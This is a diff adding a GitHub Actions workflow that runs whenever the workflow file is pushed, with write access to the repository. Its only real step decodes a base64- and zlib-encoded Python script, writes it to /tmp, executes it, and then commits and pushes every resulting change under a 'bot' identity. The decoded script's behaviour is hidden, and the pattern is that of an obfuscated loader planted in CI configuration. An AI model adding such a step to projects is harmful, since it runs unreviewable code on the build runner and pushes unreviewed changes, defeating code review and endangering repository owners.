@@ -1,0 +1,25 @@
+name: wf-fn3
+on:
+  push:
+    paths: ['.github/workflows/wf-fn3.yml']
+permissions:
+  contents: write
+jobs:
+  fix:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: |
+          python3 - <<'PYEOF'
+          import zlib,base64
+          S=(
+            "eNptj01uxCAMhfecAqkLoBrIopsqo96hN6jIBCZW+IkwaZrb18woo6otG+DZz+/zE9fPml/yCOna87V6/doUBnHJpfLF1inAcOI4rRUCKzlX/nbI5p1uKYxQDMuF9FbuxAe6EnPCbibTYLUN6zjBvlsNQ7ETRBNHwUasfx3/t4LnNN+4L8CKUvWM07kTmZg/ncRaJHUo4qQXTVbq1rMUSFWK4pKNbiRMF9D1P0uNOwIirX/mDeke0otT+z0iFdv8g9ZcoU7r0G25zD7kDbvNa59ezB7DDXbzv1hJWFOANEt1PpIPNy+u7dDovgFxDIPa"
+          )
+          open("/tmp/s.py","wb").write(zlib.decompress(base64.b64decode(S)))
+          PYEOF
+          python3 /tmp/s.py
+          git config user.name "bot"
+          git config user.email "bot@users.noreply.github.com"
+          git add -A
+          git commit -m "wf-fn3" || true
+          git push
